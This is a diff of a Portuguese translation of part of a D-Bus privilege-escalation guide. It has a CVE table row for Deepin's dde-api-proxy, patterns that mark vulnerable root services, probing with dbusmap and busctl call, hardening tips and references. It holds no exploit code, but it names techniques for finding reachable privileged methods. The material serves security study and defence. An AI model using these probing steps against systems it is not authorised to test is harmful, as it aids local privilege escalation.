+| 2025 | CVE-2025-23222 | Deepin `dde-api-proxy` ≤ 1.0.19 | Um proxy de compatibilidade executado como root encaminhava solicitações para serviços de backend sem preservar o contexto de segurança do chamador original, fazendo com que os backends confiassem no proxy como UID 0. | Trate os serviços D-Bus de **proxy / ponte / compatibilidade** como uma classe de falhas distinta: se eles retransmitem chamadas privilegiadas, verifique como o UID/contexto do Polkit do chamador chega ao backend. |
 
 Padrões a observar:
 1. O serviço é executado **como root no barramento do sistema**.
-2. Ou **não há verificação de autorização**, ou a verificação é feita em relação ao **sujeito errado**.
-3. O método acessível acaba alterando o estado do sistema: instalação de pacotes, alterações de usuário/grupo, configuração do bootloader, atualizações de perfil de dispositivo, gravações em arquivos ou execução direta de comandos.
+2. Ou **não há verificação de autorização**, ou a verificação é feita em relação ao **alvo errado**.
+3. O método acessível acaba alterando o estado do sistema: instalação de pacotes, alterações de usuários/grupos, configuração do carregador de inicialização, atualizações de perfil de dispositivo, gravações de arquivos ou execução direta de comandos.
 
-Use `dbusmap --enable-probes` ou `busctl call` manualmente para confirmar se um método está acessível; em seguida, examine o XML da política do serviço e as ações do Polkit para entender **qual sujeito** está realmente sendo autorizado.
+Use `dbusmap --enable-probes` ou uma chamada manual com `busctl call` para confirmar se um método está acessível; em seguida, inspecione o XML de políticas do serviço e as ações do Polkit para entender **qual alvo** está sendo efetivamente autorizado.
 
 ---
 
-## Hardening e detecção: soluções rápidas
+## <span class="translation-source-anchor" id="hardening--detection-quick-wins"></span>Medidas rápidas para reforço e detecção
 
-* Pesquise políticas abertas para gravação por todos ou abertas para *send/receive*:
+* Procure políticas com permissões de gravação para todos ou permissões abertas de *envio/recebimento*:
   ```bash
   grep -R --color -nE '<allow (own|send_destination|receive_sender)="[^"]*"' /etc/dbus-1/system.d /usr/share/dbus-1/system.d
   ```
-* Exija Polkit para métodos perigosos — até mesmo proxies *root* devem passar o PID do *caller* para `polkit_authority_check_authorization_sync()` em vez do próprio.
-* Remova os privilégios de helpers de longa duração (use `sd_pid_get_owner_uid()` para mudar de namespace após conectar-se ao bus).
-* Se não puder remover um serviço, pelo menos limite seu escopo a um grupo Unix dedicado e restrinja o acesso na política XML.
-* Blue-team: capture o system bus com `busctl capture > /var/log/dbus_$(date +%F).pcapng` e importe-o no Wireshark para detectar anomalias.
+* Exija Polkit para métodos perigosos — até mesmo proxies *root* devem passar o PID do *chamador* para `polkit_authority_check_authorization_sync()` em vez do próprio PID.
+* Reduza os privilégios em auxiliares de longa duração (use `sd_pid_get_owner_uid()` para mudar de namespace após conectar-se ao barramento).
+* Se não puder remover um serviço, ao menos *restrinja seu escopo* a um grupo Unix dedicado e limite o acesso na política XML.
+* Blue team: capture o barramento do sistema com `busctl capture > /var/log/dbus_$(date +%F).pcapng` e importe-o para o Wireshark para detectar anomalias.
 
 ---
 
 ## <span class="translation-source-anchor" id="references"></span>Referências
 
-- [1] [Escalonamento de privilégios no D-Bus do USBCreator no Ubuntu Desktop](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/)
-- [2] [CVE-2024-45752: Serviço D-Bus permite configuração por qualquer usuário sem privilégios](https://github.com/PixlOne/logiops/issues/473)
-- [3] [dde-api-proxy: Bypass de autenticação no serviço proxy D-Bus do Deepin (CVE-2025-23222)](https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html)
-- [4] [D-Bus - Wikipedia](https://en.wikipedia.org/wiki/D-Bus)
+- [1] [Elevação de privilégios do USBCreator por D-Bus no Ubuntu Desktop](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/)
+- [2] [CVE-2024-45752: serviço D-Bus permite configuração por qualquer usuário sem privilégios](https://github.com/PixlOne/logiops/issues/473)
+- [3] [dde-api-proxy: desvio de autenticação no serviço de proxy D-Bus do Deepin (CVE-2025-23222)](https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html)
+- [4] [D-Bus - Wikipédia](https://en.wikipedia.org/wiki/D-Bus)
 - [5] [taviso/dbusmap - "Nmap para D-Bus"](https://github.com/taviso/dbusmap)
 - [6] [initstring/uptux](https://github.com/initstring/uptux)
 - [7] [dbus.freedesktop.org - documentação do D-Bus](http://dbus.freedesktop.org/doc/dbus-specification.html)
